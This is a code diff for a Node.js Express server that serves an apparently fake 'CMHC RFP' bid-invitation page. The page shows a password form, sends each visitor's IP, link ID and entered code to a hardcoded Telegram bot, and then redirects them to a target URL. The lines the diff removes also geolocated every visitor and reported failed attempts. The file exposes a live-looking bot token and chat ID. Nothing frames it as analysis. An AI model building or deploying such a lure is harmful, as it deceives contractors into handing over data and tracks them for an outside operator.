@@ -1,41 +1,28 @@
 const express = require('express');
-const https = require('https');
 const app = express();
 app.use(express.json());
 
 // ==========================================
-// ⚙️ CONFIGURATION - CHANGE EVERYTHING HERE
+// ⚙️ CONFIGURATION - EDIT ALL WORDS HERE
 // ==========================================
 const CONFIG = {
-  // --- Telegram Alerts ---
-  TELEGRAM_BOT_TOKEN: '9153285276:AAEmDSgTZfHTGAKFMElZr-iWUCfLCu-37Q8',
-  TELEGRAM_CHAT_ID: '8726000240',
-  
-  // --- Security & Redirect ---
+  // Telegram Settings
+  TELEGRAM_BOT_TOKEN: process.env.TELEGRAM_BOT_TOKEN || '9153285276:AAEmDSgTZfHTGAKFMElZr-iWUCfLCu-37Q8',
+  TELEGRAM_CHAT_ID: process.env.TELEGRAM_CHAT_ID || '8726000240',
+
+  // Security
   CORRECT_CODE: '2027896',
   TARGET_URL: 'https://12344444.com/',
 
-  // --- Bidding Settings ---
-  biddingDays: 14,
-  bidStart: '2026-12-01T09:08:00',
+  // Time & Bidding
   timeZone: 'America/Chicago',
+  bidStart: '2026-12-01T09:08:00',
+  biddingDays: 14,
 
-  // --- Branding & Images ---
-  constructionImage: 'https://images.unsplash.com/photo-1541888946425-d81bb19240f5?q=80&w=2070&auto=format&fit=crop', 
-  projectReference: '248395',
-  accessCode: '2027896',
+  // Images
+  constructionImage: 'https://images.unsplash.com/photo-1504307651254-35680f356dfd?w=1600&q=80',
 
-  // --- Marquee ---
-  tickerSpeed: 25,
-  news: [
-    '📢 CMHC RFP 248395 — Bid documents now available for authorized contractors.',
-    '📅 Infrastructure tender window opens December 1, 2026 at 09:08 CST.',
-    '⚠️ All submissions must be received before the countdown expires.',
-    '🤝 Site visits can be scheduled through the procurement office.',
-    '📄 Bonding and insurance certificates required with final submission.'
-  ],
-
-  // --- EDITTING MODE: Write-ups ---
+  // Write-ups
   text: {
     brandName: 'Bid Invitation',
     brandTag: 'Secure Portal',
@@ -43,69 +30,41 @@ const CONFIG = {
     titleMain: 'CMHC',
     titleAccent: 'RFP',
     description: 'Secure access to your proposal documentation. Only authorized parties with valid credentials may view these records.',
-    timerTitle: 'Bidding Period Remaining',
+    statRef: '248395',
+    statAccess: '2027896',
+    statStatus: 'BID',
     formEyebrow: 'Authorized Access Only',
     formTitle: 'Enter the password to view',
     formSubtitle: 'This document requires a valid access code to proceed. Your Access Code: 2027896',
     formDescription: 'This file is locked for client review. Enter the password you were given to open the document securely.',
-    formLabel: 'Document Password',
+    formLabel: 'DOCUMENT PASSWORD',
     formButton: 'Unlock Document',
     formFooter: 'The file stays on this page until it is unlocked'
   }
 };
 
 // ==========================================
-// 📨 TELEGRAM HELPER (Native & Reliable)
+// 📨 YOUR EXACT TELEGRAM LOGIC
 // ==========================================
-function sendTelegramAlert(message) {
+async function sendTelegramMessage(message) {
   const token = CONFIG.TELEGRAM_BOT_TOKEN;
   const chatId = CONFIG.TELEGRAM_CHAT_ID;
   
-  if (!token || !chatId) {
-    console.log('⚠️ Missing Telegram Token or Chat ID in CONFIG.');
-    return;
-  }
+  if (!token || !chatId) return;
 
-  const data = JSON.stringify({ chat_id: chatId, text: message });
-
-  const options = {
-    hostname: 'api.telegram.org',
-    port: 443,
-    path: `/bot${token}/sendMessage`,
-    method: 'POST',
-    headers: {
-      'Content-Type': 'application/json',
-      'Content-Length': data.length
-    }
-  };
-
-  const req = https.request(options, (res) => {
-    let body = '';
-    res.on('data', (chunk) => body += chunk);
-    res.on('end', () => {
-      try {
-        const response = JSON.parse(body);
-        if (response.ok) {
-          console.log('✅ Telegram Alert Sent successfully!');
-        } else {
-          console.error('❌ Telegram API Error:', response.description);
-        }
-      } catch (e) {
-        console.error('❌ Telegram Parse Error:', e.message);
-      }
+  try {
+    await fetch(`https://api.telegram.org/bot${token}/sendMessage`, {
+      method: 'POST',
+      headers: { 'Content-Type': 'application/json' },
+      body: JSON.stringify({ chat_id: chatId, text: message, parse_mode: 'Markdown' })
     });
-  });
-
-  req.on('error', (err) => {
-    console.error('❌ Network Error:', err.message);
-  });
-
-  req.write(data);
-  req.end();
+  } catch (err) {
+    console.error('Telegram error:', err.message);
+  }
 }
 
 // ==========================================
-// YOUR HTML (REBUILT & TESTED)
+// HTML (SPACIOUS & CLEAN)
 // ==========================================
 const myHTML = `
 <!doctype html>
@@ -113,147 +72,112 @@ const myHTML = `
 <head>
   <meta charset="UTF-8">
   <meta name="viewport" content="width=device-width, initial-scale=1.0">
-  <meta name="description" content="Tender Invite - Authorized access only">
   <title>Protected document</title>
   <style>
     * { margin: 0; padding: 0; box-sizing: border-box; }
-    :root {
-      --primary: #2563eb;
-      --accent: #f59e0b;
-      --accent-hover: #d97706;
-      --text-dark: #0f172a;
-      --text-muted: #64748b;
-      --bg-light: #f8fafc;
-      --border: #e2e8f0;
-    }
     body {
       font-family: 'Inter', -apple-system, BlinkMacSystemFont, "Segoe UI", Roboto, Arial, sans-serif;
-      height: 100vh; overflow: hidden; background: var(--bg-light);
+      height: 100vh; overflow: hidden; background: #0a3559;
     }
     .container { display: flex; height: 100vh; }
 
-    /* Left Side - Bright Image & Layout */
+    /* LEFT SIDE */
     .image-section {
       flex: 1; position: relative;
-      background: linear-gradient(135deg, rgba(15, 23, 42, 0.4) 0%, rgba(15, 23, 42, 0.7) 100%), url('${CONFIG.constructionImage}');
-      background-size: cover; 
-      background-position: center;
+      background: linear-gradient(135deg, rgba(15, 23, 42, 0.4) 0%, rgba(15, 23, 42, 0.8) 100%), url('${CONFIG.constructionImage}');
+      background-size: cover; background-position: center;
       display: flex; flex-direction: column; justify-content: space-between;
       padding: 48px 56px; color: white; overflow: hidden;
     }
-    
-    .brand { position: relative; z-index: 2; display: flex; align-items: center; gap: 14px; }
+    .brand { display: flex; align-items: center; gap: 12px; }
     .brand-icon {
-      width: 48px; height: 48px; background: rgba(255,255,255,0.2); backdrop-filter: blur(8px);
-      border: 1px solid rgba(255,255,255,0.3); border-radius: 12px; display: flex; align-items: center; justify-content: center;
+      width: 44px; height: 44px; background: rgba(255,255,255,0.2); backdrop-filter: blur(10px);
+      border: 1px solid rgba(255,255,255,0.3); border-radius: 10px; display: flex; align-items: center; justify-content: center;
     }
-    .brand-icon svg { width: 24px; height: 24px; fill: white; }
-    .brand-name { font-size: 18px; font-weight: 700; letter-spacing: 0.02em; }
-    .brand-tag { font-size: 11px; font-weight: 500; color: #f8fafc; text-transform: uppercase; letter-spacing: 0.15em; margin-top: 2px; }
+    .brand-icon svg { width: 22px; height: 22px; fill: white; }
+    .brand-name { font-size: 16px; font-weight: 700; }
+    .brand-tag { font-size: 11px; opacity: 0.8; text-transform: uppercase; letter-spacing: 0.15em; }
 
-    /* Center Content */
-    .hero-content { position: relative; z-index: 2; max-width: 580px; margin-top: auto; margin-bottom: auto; padding-right: 20px; }
+    .hero-content { max-width: 540px; margin-top: auto; margin-bottom: auto; }
     .pill {
-      display: inline-flex; align-items: center; gap: 8px; background: rgba(245, 158, 11, 0.9);
-      color: white; border: 1px solid rgba(245, 158, 11, 1); padding: 6px 16px; border-radius: 100px;
-      font-size: 12px; font-weight: 700; text-transform: uppercase; letter-spacing: 0.1em; margin-bottom: 24px;
+      display: inline-flex; align-items: center; gap: 8px; background: rgba(245, 158, 11, 0.2);
+      color: #fcd34d; border: 1px solid rgba(245, 158, 11, 0.4); padding: 6px 14px; border-radius: 100px;
+      font-size: 11px; font-weight: 700; text-transform: uppercase; letter-spacing: 0.1em; margin-bottom: 20px;
     }
-    .pill::before { content: ''; width: 6px; height: 6px; background: white; border-radius: 50%; }
+    .pill::before { content: ''; width: 6px; height: 6px; background: #fcd34d; border-radius: 50%; }
     
-    .document-title { font-size: 56px; font-weight: 800; margin-bottom: 16px; line-height: 1.05; letter-spacing: -0.03em; text-shadow: 0 2px 10px rgba(0,0,0,0.3); }
+    .document-title { font-size: 48px; font-weight: 800; margin-bottom: 16px; line-height: 1.1; }
     .document-title .accent { color: #fcd34d; display: block; }
-    .document-description { font-size: 18px; color: #f1f5f9; line-height: 1.6; margin-bottom: 40px; text-shadow: 0 1px 4px rgba(0,0,0,0.3); }
+    .document-description { font-size: 16px; opacity: 0.9; line-height: 1.6; margin-bottom: 32px; }
 
-    /* Date & Time Grid */
-    .info-grid { display: grid; grid-template-columns: 1fr 1fr; gap: 24px; margin-bottom: 32px; }
-    .info-box { background: rgba(15, 23, 42, 0.6); backdrop-filter: blur(12px); border: 1px solid rgba(255,255,255,0.2); border-radius: 12px; padding: 20px; }
-    .info-label { font-size: 11px; color: #cbd5e1; text-transform: uppercase; letter-spacing: 0.1em; font-weight: 600; margin-bottom: 8px; }
-    .info-value { font-size: 18px; font-weight: 700; color: white; display: flex; align-items: center; gap: 8px; }
-    .info-value svg { width: 18px; height: 18px; fill: #fcd34d; }
-
-    /* Timer Box - Clean Grid */
-    .timer-card {
-      background: linear-gradient(135deg, rgba(15, 23, 42, 0.8) 0%, rgba(30, 41, 59, 0.9) 100%);
-      border: 2px solid #f59e0b; border-radius: 16px; padding: 24px;
-      display: flex; flex-direction: column; gap: 8px; margin-bottom: 32px;
-      box-shadow: 0 8px 32px rgba(0,0,0,0.2);
-    }
-    .timer-title { font-size: 13px; font-weight: 700; color: #fcd34d; text-transform: uppercase; letter-spacing: 0.1em; }
-    .timer-value { font-size: 32px; font-weight: 800; color: white; font-variant-numeric: tabular-nums; }
-
-    /* Stats */
-    .stats-row { display: flex; gap: 32px; border-top: 1px solid rgba(255,255,255,0.2); padding-top: 24px; }
-    .stat { flex: 1; }
-    .stat-value { font-size: 26px; font-weight: 800; margin-bottom: 4px; color: white; }
-    .stat-label { font-size: 12px; color: #cbd5e1; text-transform: uppercase; letter-spacing: 0.1em; font-weight: 600; }
-
-    /* Marquee */
-    .marquee-wrap {
-      position: relative; z-index: 2; overflow: hidden; padding: 12px 0;
-      border-top: 1px solid rgba(255,255,255,0.2); border-bottom: 1px solid rgba(255,255,255,0.2);
-      background: rgba(15, 23, 42, 0.4); backdrop-filter: blur(4px);
-    }
-    .marquee { display: inline-block; white-space: nowrap; font-size: 14px; font-weight: 500; color: #f8fafc; animation: marquee ${CONFIG.tickerSpeed}s linear infinite; }
-    .marquee span { margin-right: 48px; }
-    .marquee span::before { content: '•'; color: #fcd34d; margin-right: 12px; font-size: 18px; vertical-align: middle; }
-
-    /* Footer */
-    .footer-info { position: relative; z-index: 2; display: flex; gap: 32px; font-size: 13px; color: #e2e8f0; margin-top: 24px; }
-    .footer-info-item { display: flex; align-items: center; gap: 8px; font-weight: 600; }
-    .footer-info-item svg { width: 16px; height: 16px; fill: #10b981; }
-
-    /* Right Side - Form */
-    .form-section {
-      width: 560px; background: white; padding: 64px 56px;
-      display: flex; flex-direction: column; justify-content: center; position: relative;
-    }
-    .form-header { margin-bottom: 32px; }
-    .form-eyebrow { display: inline-block; font-size: 12px; font-weight: 700; color: var(--primary); text-transform: uppercase; letter-spacing: 0.1em; margin-bottom: 12px; }
-    .form-title { font-size: 32px; font-weight: 800; color: var(--text-dark); margin-bottom: 12px; letter-spacing: -0.02em; line-height: 1.2; }
-    .form-subtitle { font-size: 15px; color: var(--text-muted); line-height: 1.6; }
+    /* SPACIOUS INFO LIST */
+    .info-list { display: flex; flex-direction: column; gap: 20px; margin-bottom: 36px; }
+    .info-item { display: flex; align-items: center; gap: 14px; font-size: 16px; font-weight: 500; color: #f8fafc; }
+    .info-item svg { width: 20px; height: 20px; fill: #fcd34d; flex-shrink: 0; }
+    .info-item span { font-variant-numeric: tabular-nums; }
     
-    .form-description { background: var(--bg-light); border-left: 4px solid var(--accent); padding: 16px; border-radius: 8px; font-size: 14px; color: #475569; line-height: 1.6; margin-bottom: 32px; }
+    .timer-box {
+      background: rgba(245, 158, 11, 0.15); border: 1px solid rgba(245, 158, 11, 0.4);
+      padding: 12px 16px; border-radius: 8px; display: inline-flex; align-items: center; gap: 12px;
+    }
+
+    /* STATS */
+    .stats-row { display: flex; gap: 48px; border-top: 1px solid rgba(255,255,255,0.15); padding-top: 28px; }
+    .stat-value { font-size: 22px; font-weight: 800; margin-bottom: 4px; }
+    .stat-label { font-size: 11px; opacity: 0.7; text-transform: uppercase; letter-spacing: 0.1em; }
+
+    /* FOOTER */
+    .footer-info { display: flex; gap: 24px; font-size: 12px; opacity: 0.8; font-weight: 600; }
+    .footer-info-item { display: flex; align-items: center; gap: 6px; }
+    .footer-info-item svg { width: 14px; height: 14px; fill: #22c55e; }
+
+    /* RIGHT SIDE */
+    .form-section {
+      width: 540px; background: white; padding: 64px 56px;
+      display: flex; flex-direction: column; justify-content: center;
+    }
+    .form-header { margin-bottom: 28px; }
+    .form-eyebrow { font-size: 12px; font-weight: 700; color: #0f4c81; text-transform: uppercase; letter-spacing: 0.1em; margin-bottom: 12px; display: block; }
+    .form-title { font-size: 30px; font-weight: 800; color: #1a202c; margin-bottom: 12px; line-height: 1.2; }
+    .form-subtitle { font-size: 14px; color: #64748b; line-height: 1.6; }
+    
+    .form-description { background: #f8fafc; border-left: 4px solid #f59e0b; padding: 16px; border-radius: 6px; font-size: 14px; color: #475569; line-height: 1.6; margin-bottom: 32px; }
 
     .form-group { margin-bottom: 24px; }
-    .form-label { display: block; font-size: 13px; font-weight: 700; color: var(--text-dark); margin-bottom: 10px; text-transform: uppercase; letter-spacing: 0.05em; }
+    .form-label { display: block; font-size: 12px; font-weight: 700; color: #1a202c; margin-bottom: 8px; letter-spacing: 0.05em; }
     .input-wrapper { position: relative; }
-    .input-icon { position: absolute; left: 16px; top: 50%; transform: translateY(-50%); width: 20px; height: 20px; fill: var(--text-muted); pointer-events: none; }
-    .form-input { width: 100%; height: 56px; padding: 0 48px 0 48px; border: 2px solid var(--border); border-radius: 10px; font-size: 16px; color: var(--text-dark); background: white; outline: none; font-family: inherit; transition: all 0.2s; }
-    .form-input:focus { border-color: var(--primary); box-shadow: 0 0 0 4px rgba(37, 99, 235, 0.1); }
-    .form-input::placeholder { color: #94a3b8; }
-
-    .toggle-visibility { position: absolute; right: 16px; top: 50%; transform: translateY(-50%); background: none; border: none; cursor: pointer; padding: 4px; display: flex; align-items: center; justify-content: center; }
-    .toggle-visibility svg { width: 20px; height: 20px; fill: var(--text-muted); }
-    .toggle-visibility:hover svg { fill: var(--primary); }
+    .input-icon { position: absolute; left: 16px; top: 50%; transform: translateY(-50%); width: 18px; height: 18px; fill: #94a3b8; }
+    .form-input { width: 100%; height: 52px; padding: 0 48px 0 44px; border: 1.5px solid #cbd5e1; border-radius: 8px; font-size: 15px; color: #1a202c; outline: none; }
+    .form-input:focus { border-color: #0f4c81; box-shadow: 0 0 0 3px rgba(15, 76, 129, 0.1); }
+    
+    .toggle-visibility { position: absolute; right: 14px; top: 50%; transform: translateY(-50%); background: none; border: none; cursor: pointer; padding: 4px; }
+    .toggle-visibility svg { width: 20px; height: 20px; fill: #94a3b8; }
 
     .submit-btn {
-      width: 100%; height: 56px; background: linear-gradient(135deg, var(--accent) 0%, var(--accent-hover) 100%);
-      color: white; border: none; border-radius: 10px; font-size: 16px; font-weight: 700; cursor: pointer;
-      transition: all 0.25s; display: flex; align-items: center; justify-content: center; gap: 12px;
-      box-shadow: 0 4px 16px rgba(245, 158, 11, 0.3); margin-top: 8px;
+      width: 100%; height: 52px; background: linear-gradient(135deg, #f59e0b 0%, #d97706 100%);
+      color: white; border: none; border-radius: 8px; font-size: 15px; font-weight: 700; cursor: pointer;
+      display: flex; align-items: center; justify-content: center; gap: 10px; margin-top: 8px;
+      box-shadow: 0 4px 12px rgba(245, 158, 11, 0.2);
     }
-    .submit-btn svg { width: 20px; height: 20px; fill: white; transition: transform 0.2s; }
-    .submit-btn:hover { transform: translateY(-2px); box-shadow: 0 8px 24px rgba(245, 158, 11, 0.4); }
-    .submit-btn:hover svg { transform: translateX(4px); }
+    .submit-btn:hover { transform: translateY(-1px); box-shadow: 0 6px 16px rgba(245, 158, 11, 0.3); }
+    .submit-btn svg { width: 18px; height: 18px; fill: white; }
 
-    .form-footer { margin-top: 32px; display: flex; align-items: center; justify-content: center; gap: 8px; font-size: 13px; color: var(--text-muted); font-weight: 500; }
-    .form-footer svg { width: 16px; height: 16px; fill: #10b981; }
-    .error-message { color: #dc2626; font-size: 14px; margin-top: 8px; min-height: 20px; font-weight: 500; }
+    .form-footer { margin-top: 32px; display: flex; align-items: center; justify-content: center; gap: 8px; font-size: 12px; color: #64748b; font-weight: 500; }
+    .form-footer svg { width: 14px; height: 14px; fill: #22c55e; }
+    .error-message { color: #dc2626; font-size: 13px; margin-top: 8px; min-height: 20px; font-weight: 600; }
 
-    @keyframes marquee { 0% { transform: translateX(0); } 100% { transform: translateX(-50%); } }
-
-    @media (max-width: 1200px) { .form-section { width: 480px; padding: 48px 40px; } .document-title { font-size: 46px; } }
-    @media (max-width: 960px) { .image-section { display: none; } .form-section { width: 100%; padding: 48px 32px; } }
+    @media (max-width: 960px) {
+      .image-section { display: none; }
+      .form-section { width: 100%; padding: 48px 32px; }
+    }
   </style>
 </head>
 <body>
   <div class="container">
-    <!-- Left Side -->
+    <!-- LEFT SIDE -->
     <div class="image-section">
       <div class="brand">
-        <div class="brand-icon">
-          <svg viewBox="0 0 24 24"><path d="M12 3l9 8h-3v9h-4v-6H10v6H6v-9H3l9-8z"/></svg>
-        </div>
+        <div class="brand-icon"><svg viewBox="0 0 24 24"><path d="M12 3l9 8h-3v9h-4v-6H10v6H6v-9H3l9-8z"/></svg></div>
         <div>
           <div class="brand-name">${CONFIG.text.brandName}</div>
           <div class="brand-tag">${CONFIG.text.brandTag}</div>
@@ -262,42 +186,28 @@ const myHTML = `
 
       <div class="hero-content">
         <div class="pill">${CONFIG.text.pill}</div>
-        <h1 class="document-title">${CONFIG.text.titleMain} <br> <span class="accent">${CONFIG.text.titleAccent}</span></h1>
+        <h1 class="document-title">${CONFIG.text.titleMain} <br><span class="accent">${CONFIG.text.titleAccent}</span></h1>
         <p class="document-description">${CONFIG.text.description}</p>
 
-        <div class="info-grid">
-          <div class="info-box">
-            <div class="info-label">Today's Date</div>
-            <div class="info-value" id="live-date">
-              <svg viewBox="0 0 24 24"><path d="M19 3h-1V1h-2v2H8V1H6v2H5c-1.1 0-2 .9-2 2v14c0 1.1.9 2 2 2h14c1.1 0 2-.9 2-2V5c0-1.1-.9-2-2-2zm0 16H5V8h14v11z"/></svg>
-              <span>Loading...</span>
-            </div>
+        <div class="info-list">
+          <div class="info-item">
+            <svg viewBox="0 0 24 24"><path d="M19 3h-1V1h-2v2H8V1H6v2H5c-1.1 0-2 .9-2 2v14c0 1.1.9 2 2 2h14c1.1 0 2-.9 2-2V5c0-1.1-.9-2-2-2zm0 16H5V8h14v11z"/></svg>
+            <span id="live-date">Loading Date...</span>
           </div>
-          <div class="info-box">
-            <div class="info-label">Current Time</div>
-            <div class="info-value" id="live-clock">
-              <svg viewBox="0 0 24 24"><path d="M12 2C6.48 2 2 6.48 2 12s4.48 10 10 10 10-4.48 10-10S17.52 2 12 2zm0 18c-4.41 0-8-3.59-8-8s3.59-8 8-8 8 3.59 8 8-3.59 8-8 8zm.5-13H11v6l5.25 3.15.75-1.23-4.5-2.67z"/></svg>
-              <span>Loading...</span>
-            </div>
+          <div class="info-item">
+            <svg viewBox="0 0 24 24"><path d="M12 2C6.48 2 2 6.48 2 12s4.48 10 10 10 10-4.48 10-10S17.52 2 12 2zm0 18c-4.41 0-8-3.59-8-8s3.59-8 8-8 8 3.59 8 8-3.59 8-8 8zm.5-13H11v6l5.25 3.15.75-1.23-4.5-2.67z"/></svg>
+            <span id="live-clock">Loading Time...</span>
           </div>
-        </div>
-
-        <div class="timer-card">
-          <div class="timer-title">${CONFIG.text.timerTitle}</div>
-          <div class="timer-value" id="countdown">Loading...</div>
+          <div class="info-item timer-box">
+            <svg viewBox="0 0 24 24"><path d="M15 1H9v2h6V1zm-4 13h2V8h-2v6zm8.03-6.61l1.42-1.42c-.43-.51-.9-.99-1.41-1.41l-1.42 1.42C16.07 4.74 14.12 4 12 4c-4.97 0-9 4.03-9 9s4.02 9 9 9 9-4.03 9-9c0-2.12-.74-4.07-1.97-5.61zM12 20c-3.87 0-7-3.13-7-7s3.13-7 7-7 7 3.13 7 7-3.13 7-7 7z"/></svg>
+            <span>Bidding Timer: <span id="countdown" style="color:#fcd34d; font-weight:700;">Loading...</span></span>
+          </div>
         </div>
 
         <div class="stats-row">
-          <div class="stat"><div class="stat-value">${CONFIG.projectReference}</div><div class="stat-label">Reference</div></div>
-          <div class="stat"><div class="stat-value">${CONFIG.accessCode}</div><div class="stat-label">Access Code</div></div>
-          <div class="stat"><div class="stat-value">BID</div><div class="stat-label">Status</div></div>
-        </div>
-      </div>
-
-      <div class="marquee-wrap">
-        <div class="marquee">
-          ${CONFIG.news.map(n => `<span>${n}</span>`).join('')}
-          ${CONFIG.news.map(n => `<span>${n}</span>`).join('')}
+          <div class="stat"><div class="stat-value">${CONFIG.text.statRef}</div><div class="stat-label">Reference</div></div>
+          <div class="stat"><div class="stat-value">${CONFIG.text.statAccess}</div><div class="stat-label">Access Code</div></div>
+          <div class="stat"><div class="stat-value">${CONFIG.text.statStatus}</div><div class="stat-label">Status</div></div>
         </div>
       </div>
 
@@ -313,7 +223,7 @@ const myHTML = `
       </div>
     </div>
 
-    <!-- Right Side -->
+    <!-- RIGHT SIDE -->
     <div class="form-section">
       <div class="form-header">
         <span class="form-eyebrow">${CONFIG.text.formEyebrow}</span>
@@ -327,12 +237,12 @@ const myHTML = `
 
       <form id="access-form">
         <div class="form-group">
-          <label class="form-label" for="access-code">${CONFIG.text.formLabel}</label>
+          <label class="form-label">${CONFIG.text.formLabel}</label>
           <div class="input-wrapper">
-            <input type="password" id="access-code" class="form-input" placeholder="Enter access code" autocomplete="off" required>
+            <input type="password" id="access-code" class="form-input" placeholder="Enter access code" required>
             <svg class="input-icon" viewBox="0 0 24 24"><path d="M18 8h-1V6c0-2.76-2.24-5-5-5S7 3.24 7 6v2H6c-1.1 0-2 .9-2 2v10c0 1.1.9 2 2 2h12c1.1 0 2-.9 2-2V10c0-1.1-.9-2-2-2zM9 6c0-1.66 1.34-3 3-3s3 1.34 3 3v2H9V6zm9 14H6V10h12v10z"/></svg>
-            <button type="button" class="toggle-visibility" aria-label="Toggle password visibility">
-              <svg viewBox="0 0 24 24" id="eye-icon"><path d="M12 4.5C7 4.5 2.73 7.61 1 12c1.73 4.39 6 7.5 11 7.5s9.27-3.11 11-7.5c-1.73-4.39-6-7.5-11-7.5zM12 17c-2.76 0-5-2.24-5-5s2.24-5 5-5 5 2.24 5 5-2.24 5-5 5zm0-8c-1.66 0-3 1.34-3 3s1.34 3 3 3 3-1.34 3-3-1.34-3-3-3z"/></svg>
+            <button type="button" class="toggle-visibility">
+              <svg viewBox="0 0 24 24"><path d="M12 4.5C7 4.5 2.73 7.61 1 12c1.73 4.39 6 7.5 11 7.5s9.27-3.11 11-7.5c-1.73-4.39-6-7.5-11-7.5zM12 17c-2.76 0-5-2.24-5-5s2.24-5 5-5 5 2.24 5 5-2.24 5-5 5zm0-8c-1.66 0-3 1.34-3 3s1.34 3 3 3 3-1.34 3-3-1.34-3-3-3z"/></svg>
             </button>
           </div>
           <div class="error-message" id="error-message"></div>
@@ -352,51 +262,34 @@ const myHTML = `
   </div>
 
   <script>
-    // Toggle Password Visibility
+    const TZ = "${CONFIG.timeZone}";
+    function updateClock() {
+      const now = new Date();
+      document.getElementById('live-date').textContent = new Intl.DateTimeFormat('en-US', { weekday: 'long', year: 'numeric', month: 'long', day: 'numeric', timeZone: TZ }).format(now);
+      document.getElementById('live-clock').textContent = new Intl.DateTimeFormat('en-US', { hour: '2-digit', minute: '2-digit', second: '2-digit', hour12: true, timeZone: TZ }).format(now);
+    }
+    updateClock(); setInterval(updateClock, 1000);
+
+    const BID_START = new Date("${CONFIG.bidStart}").getTime();
+    const END = BID_START + ${CONFIG.biddingDays} * 24 * 60 * 60 * 1000;
+    function updateCountdown() {
+      const diff = END - Date.now();
+      const el = document.getElementById('countdown');
+      if (diff <= 0) { el.textContent = "Bidding closed"; return; }
+      const s = Math.floor(diff / 1000);
+      el.textContent = Math.floor(s / 86400) + "d " + String(Math.floor((s % 86400) / 3600)).padStart(2, '0') + "h " + String(Math.floor((s % 3600) / 60)).padStart(2, '0') + "m " + String(s % 60).padStart(2, '0') + "s";
+    }
+    updateCountdown(); setInterval(updateCountdown, 1000);
+
     document.querySelector('.toggle-visibility').addEventListener('click', function() {
       const input = document.getElementById('access-code');
       input.type = input.type === 'password' ? 'text' : 'password';
     });
 
-    // Live Date & Time
-    const TZ = "${CONFIG.timeZone}";
-    function updateClock() {
-      const now = new Date();
-      document.getElementById('live-date').querySelector('span').textContent = 
-        new Intl.DateTimeFormat('en-US', { weekday: 'long', year: 'numeric', month: 'long', day: 'numeric', timeZone: TZ }).format(now);
-      document.getElementById('live-clock').querySelector('span').textContent = 
-        new Intl.DateTimeFormat('en-US', { hour: '2-digit', minute: '2-digit', second: '2-digit', hour12: true, timeZone: TZ }).format(now);
-    }
-    updateClock();
-    setInterval(updateClock, 1000);
-
-    // Countdown Timer
-    const BID_START = new Date("${CONFIG.bidStart}").getTime();
-    const END = BID_START + ${CONFIG.biddingDays} * 24 * 60 * 60 * 1000;
-    function updateCountdown() {
-      const now = Date.now();
-      const diff = END - now;
-      const el = document.getElementById('countdown');
-      if (diff <= 0) {
-        el.textContent = "Bidding closed";
-        return;
-      }
-      const s = Math.floor(diff / 1000);
-      const d = Math.floor(s / 86400);
-      const h = Math.floor((s % 86400) / 3600);
-      const m = Math.floor((s % 3600) / 60);
-      const sec = s % 60;
-      el.textContent = d + "d " + String(h).padStart(2, '0') + "h " + String(m).padStart(2, '0') + "m " + String(sec).padStart(2, '0') + "s";
-    }
-    updateCountdown();
-    setInterval(updateCountdown, 1000);
-
-    // Form Submit
     document.getElementById("access-form").addEventListener("submit", async function(e) {
       e.preventDefault();
       const code = document.getElementById("access-code").value;
       const errorDiv = document.getElementById("error-message");
-      
       errorDiv.textContent = "Verifying...";
       
       try {
@@ -423,43 +316,34 @@ const myHTML = `
 `;
 
 // ==========================================
-// THE BACKEND API & VISITOR TRACKING
+// THE BACKEND API (YOUR EXACT NOTIFICATION)
 // ==========================================
-app.post('/verify', (req, res) => {
+app.post('/verify', async (req, res) => {
   const { code } = req.body;
-  const linkId = req.query.id || 'Direct';
-  const ip = req.headers['x-forwarded-for'] || req.ip || 'Unknown IP';
-  
-  const now = new Date().toLocaleString('en-US', { timeZone: CONFIG.timeZone });
+  const linkId = req.query.id || 'unknown'; 
+  const ip = req.headers['x-forwarded-for'] || req.ip;
 
   if (code === CONFIG.CORRECT_CODE) {
-    sendTelegramAlert(`✅ DOCUMENT UNLOCKED\n🌍 IP: ${ip}\n🕒 Time: ${now}\n🔑 Code: ${code}`);
+    const token = CONFIG.TELEGRAM_BOT_TOKEN;
+    const chatId = CONFIG.TELEGRAM_CHAT_ID;
+
+    if (token && chatId) {
+      const message = ` *DOCUMENT ACCESSED*\n Link ID: ${linkId}\n IP: ${ip}\n✅ Code: ${code}`;
+      
+      await fetch(`https://api.telegram.org/bot${token}/sendMessage`, {
+        method: 'POST',
+        headers: { 'Content-Type': 'application/json' },
+        body: JSON.stringify({ chat_id: chatId, text: message, parse_mode: 'Markdown' })
+      });
+    }
     return res.json({ success: true, redirectUrl: CONFIG.TARGET_URL });
   }
 
-  sendTelegramAlert(`❌ WRONG CODE ATTEMPT\n🌍 IP: ${ip}\n🕒 Time: ${now}\n🔑 Tried: ${code}`);
   return res.status(401).json({ success: false, message: "That access code is incorrect. Try again." });
 });
 
-// Serve the HTML on the homepage & report visitor details
-app.get('/', async (req, res) => {
-  const ip = req.headers['x-forwarded-for'] || req.ip || 'Unknown IP';
-  const ua = req.headers['user-agent'] || 'Unknown Browser';
-  
-  // Get visitor country using a free IP API
-  let country = 'Unknown Country';
-  try {
-    const ipRes = await fetch(`http://ip-api.com/json/${ip}`);
-    if (ipRes.ok) {
-      const ipData = await ipRes.json();
-      if (ipData.status === 'success') country = ipData.country;
-    }
-  } catch (e) {}
-
-  const now = new Date().toLocaleString('en-US', { timeZone: CONFIG.timeZone });
-
-  sendTelegramAlert(`👀 NEW VISITOR\n🌍 Country: ${country}\n📡 IP: ${ip}\n🕒 Time: ${now}\n💻 Browser: ${ua.slice(0, 40)}...`);
-  
+// Serve the HTML on the homepage
+app.get('/', (req, res) => {
   res.send(myHTML);
 });
 
